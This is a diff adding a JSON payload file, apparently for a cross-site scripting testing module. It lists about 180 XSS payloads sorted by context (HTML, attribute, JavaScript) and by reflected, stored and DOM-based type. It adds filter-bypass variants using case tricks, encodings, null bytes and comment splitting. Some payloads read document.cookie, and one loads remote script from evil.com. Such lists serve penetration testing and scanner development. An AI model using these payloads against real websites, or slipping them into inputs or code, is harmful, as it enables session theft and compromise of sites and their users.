@@ -1,0 +1,238 @@
+{
+  "xss_type": {
+    "reflected": {
+      "description": "Reflected XSS - Payload in URL/request, immediately reflected in response",
+      "contexts": {
+        "html": [
+          "<script>alert('XSS')</script>",
+          "<script>alert(document.cookie)</script>",
+          "<script>alert(document.domain)</script>",
+          "<script>alert(window.origin)</script>",
+          "<img src=x onerror=alert('XSS')>",
+          "<img src=x onerror=alert(document.cookie)>",
+          "<img src=javascript:alert('XSS')>",
+          "<svg/onload=alert('XSS')>",
+          "<svg><script>alert('XSS')</script></svg>",
+          "<svg><animate onbegin=alert('XSS') attributeName=x dur=1s>",
+          "<body onload=alert('XSS')>",
+          "<body onpageshow=alert('XSS')>",
+          "<iframe src=javascript:alert('XSS')>",
+          "<iframe onload=alert('XSS')>",
+          "<input onfocus=alert('XSS') autofocus>",
+          "<input onblur=alert('XSS') autofocus>",
+          "<details open ontoggle=alert('XSS')>",
+          "<details><summary>Click</summary><script>alert('XSS')</script></details>",
+          "<video src=x onerror=alert('XSS')>",
+          "<audio src=x onerror=alert('XSS')>"
+        ],
+        "attribute": [
+          "\" onmouseover=\"alert('XSS')\"",
+          "\" onfocus=\"alert('XSS')\" autofocus=\"",
+          "\" onclick=\"alert('XSS')\"",
+          "\" onerror=\"alert('XSS')\"",
+          "' onmouseover='alert(\"XSS\")'",
+          "' onfocus='alert(\"XSS\")' autofocus='",
+          "' onclick='alert(\"XSS\")'",
+          "' onerror='alert(\"XSS\")'",
+          " onmouseover=alert('XSS') ",
+          " onfocus=alert('XSS') autofocus ",
+          " onclick=alert(1) x=",
+          "\"><script>alert('XSS')</script>",
+          "'><script>alert('XSS')</script>",
+          "\"><img src=x onerror=alert('XSS')>",
+          "\" style=\"animation-name:xss\" onanimationstart=\"alert('XSS')\""
+        ],
+        "javascript": [
+          "</script><script>alert('XSS')</script>",
+          "</script><img src=x onerror=alert('XSS')>",
+          "</script><svg/onload=alert('XSS')>",
+          "'; alert('XSS'); //",
+          "\"; alert('XSS'); //",
+          "'; alert(document.cookie); //",
+          "\"; alert(document.cookie); //",
+          "${alert('XSS')}",
+          "${alert(document.cookie)}",
+          "`; alert('XSS'); //",
+          "//'; alert('XSS'); //",
+          "/*'; alert('XSS'); //*/",
+          "<!--'; alert('XSS'); //-->",
+          "';var a=1;alert('XSS');//",
+          "\";var a=1;alert('XSS');//",
+          "1;alert('XSS')",
+          "1);alert('XSS');//"
+        ]
+      }
+    },
+    "stored": {
+      "description": "Stored XSS - Payload saved in database, executed when page loads",
+      "contexts": {
+        "html": [
+          "<script>alert('XSS')</script>",
+          "<script>alert(document.cookie)</script>",
+          "<script>alert(document.domain)</script>",
+          "<script>alert(window.origin)</script>",
+          "<img src=x onerror=alert('XSS')>",
+          "<img src=x onerror=alert(document.cookie)>",
+          "<img src=javascript:alert('XSS')>",
+          "<svg/onload=alert('XSS')>",
+          "<svg><script>alert('XSS')</script></svg>",
+          "<svg><animate onbegin=alert('XSS') attributeName=x dur=1s>",
+          "<body onload=alert('XSS')>",
+          "<body onpageshow=alert('XSS')>",
+          "<iframe src=javascript:alert('XSS')>",
+          "<iframe onload=alert('XSS')>",
+          "<input onfocus=alert('XSS') autofocus>",
+          "<input onblur=alert('XSS') autofocus>",
+          "<details open ontoggle=alert('XSS')>",
+          "<details><summary>Click</summary><script>alert('XSS')</script></details>",
+          "<video src=x onerror=alert('XSS')>",
+          "<audio src=x onerror=alert('XSS')>"
+        ],
+        "attribute": [
+          "\" onmouseover=\"alert('XSS')\"",
+          "\" onfocus=\"alert('XSS')\" autofocus=\"",
+          "\" onclick=\"alert('XSS')\"",
+          "\" onerror=\"alert('XSS')\"",
+          "' onmouseover='alert(\"XSS\")'",
+          "' onfocus='alert(\"XSS\")' autofocus='",
+          "' onclick='alert(\"XSS\")'",
+          "' onerror='alert(\"XSS\")'",
+          " onmouseover=alert('XSS') ",
+          " onfocus=alert('XSS') autofocus ",
+          " onclick=alert(1) x=",
+          "\"><script>alert('XSS')</script>",
+          "'><script>alert('XSS')</script>",
+          "\"><img src=x onerror=alert('XSS')>",
+          "\" style=\"animation-name:xss\" onanimationstart=\"alert('XSS')\""
+        ],
+        "javascript": [
+          "</script><script>alert('XSS')</script>",
+          "</script><img src=x onerror=alert('XSS')>",
+          "</script><svg/onload=alert('XSS')>",
+          "'; alert('XSS'); //",
+          "\"; alert('XSS'); //",
+          "'; alert(document.cookie); //",
+          "\"; alert(document.cookie); //",
+          "${alert('XSS')}",
+          "${alert(document.cookie)}",
+          "`; alert('XSS'); //",
+          "//'; alert('XSS'); //",
+          "/*'; alert('XSS'); //*/",
+          "<!--'; alert('XSS'); //-->",
+          "';var a=1;alert('XSS');//",
+          "\";var a=1;alert('XSS');//",
+          "1;alert('XSS')",
+          "1);alert('XSS');//"
+        ]
+      }
+    },
+    "dom_based": {
+      "description": "DOM-based XSS - Client-side JavaScript processes user input unsafely",
+      "contexts": {
+        "javascript": [
+          "</script><script>alert('XSS')</script>",
+          "</script><img src=x onerror=alert('XSS')>",
+          "</script><svg/onload=alert('XSS')>",
+          "'; alert('XSS'); //",
+          "\"; alert('XSS'); //",
+          "'; alert(document.cookie); //",
+          "\"; alert(document.cookie); //",
+          "${alert('XSS')}",
+          "${alert(document.cookie)}",
+          "`; alert('XSS'); //",
+          "//'; alert('XSS'); //",
+          "/*'; alert('XSS'); //*/",
+          "<!--'; alert('XSS'); //-->",
+          "';var a=1;alert('XSS');//",
+          "\";var a=1;alert('XSS');//",
+          "1;alert('XSS')",
+          "1);alert('XSS');//"
+        ],
+        "html": [
+          "<script>alert('XSS')</script>",
+          "<script>alert(document.cookie)</script>",
+          "<script>alert(document.domain)</script>",
+          "<script>alert(window.origin)</script>",
+          "<img src=x onerror=alert('XSS')>",
+          "<img src=x onerror=alert(document.cookie)>",
+          "<img src=javascript:alert('XSS')>",
+          "<svg/onload=alert('XSS')>",
+          "<svg><script>alert('XSS')</script></svg>",
+          "<svg><animate onbegin=alert('XSS') attributeName=x dur=1s>",
+          "<body onload=alert('XSS')>",
+          "<body onpageshow=alert('XSS')>",
+          "<iframe src=javascript:alert('XSS')>",
+          "<iframe onload=alert('XSS')>",
+          "<input onfocus=alert('XSS') autofocus>",
+          "<input onblur=alert('XSS') autofocus>",
+          "<details open ontoggle=alert('XSS')>",
+          "<details><summary>Click</summary><script>alert('XSS')</script></details>",
+          "<video src=x onerror=alert('XSS')>",
+          "<audio src=x onerror=alert('XSS')>"
+        ]
+      }
+    }
+  },
+  "bypass_techniques": {
+    "case_manipulation": [
+      "<ScRiPt>alert('XSS')</ScRiPt>",
+      "<sCrIpT>alert('XSS')</sCrIpT>",
+      "<IMG SRC=x ONERROR=alert('XSS')>",
+      "<SvG/OnLoAd=alert('XSS')>",
+      "<BODY ONLOAD=alert('XSS')>"
+    ],
+    "encoding": [
+      "&#60;script&#62;alert('XSS')&#60;/script&#62;",
+      "&#x3C;script&#x3E;alert('XSS')&#x3C;/script&#x3E;",
+      "%3Cscript%3Ealert('XSS')%3C/script%3E",
+      "%3Cimg%20src%3Dx%20onerror%3Dalert('XSS')%3E",
+      "\\u003cscript\\u003ealert('XSS')\\u003c/script\\u003e",
+      "\\x3cscript\\x3ealert('XSS')\\x3c/script\\x3e"
+    ],
+    "tag_switching": [
+      "<marquee onstart=alert('XSS')>",
+      "<select onfocus=alert('XSS') autofocus>",
+      "<textarea onfocus=alert('XSS') autofocus>",
+      "<keygen onfocus=alert('XSS') autofocus>",
+      "<object data=javascript:alert('XSS')>",
+      "<embed src=javascript:alert('XSS')>",
+      "<<script>alert('XSS')//<</script>",
+      "<script>alert('XSS')<!--"
+    ],
+    "whitespace_abuse": [
+      "<img/src=x/onerror=alert('XSS')>",
+      "<img\tsrc=x\tonerror=alert('XSS')>",
+      "<img\nsrc=x\nonerror=alert('XSS')>",
+      "<img\rsrc=x\ronerror=alert('XSS')>",
+      "<svg/onload=alert('XSS')>",
+      "<svg\nonload=alert('XSS')>"
+    ],
+    "null_byte": [
+      "<script>alert('XSS')%00</script>",
+      "<img src=x%00onerror=alert('XSS')>",
+      "<svg/onload=alert('XSS')%00>"
+    ],
+    "filter_evasion": [
+      "<scr<!--comment-->ipt>alert('XSS')</scr<!--comment-->ipt>",
+      "<img sr<!--comment-->c=x one<!--comment-->rror=alert('XSS')>",
+      "&#x3C;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3E;alert('XSS')",
+      "<ScR%69pT>alert('XSS')</sCr%69pT>",
+      "<scr<script>ipt>alert('XSS')</scr</script>ipt>",
+      "<script/src=//evil.com/xss.js>"
+    ],
+    "context_breaking": [
+      "\"><script>alert('XSS')</script><\"",
+      "'><script>alert('XSS')</script><'",
+      "</title><script>alert('XSS')</script>",
+      "</textarea><script>alert('XSS')</script>",
+      "</style><script>alert('XSS')</script>"
+    ]
+  },
+  "metadata": {
+    "generated_at": "2026-02-13T17:15:57.595970",
+    "version": "1.0.0",
+    "author": "Air University - XSS Module",
+    "module": "XSS",
+    "total_payloads": 180
+  }
+}
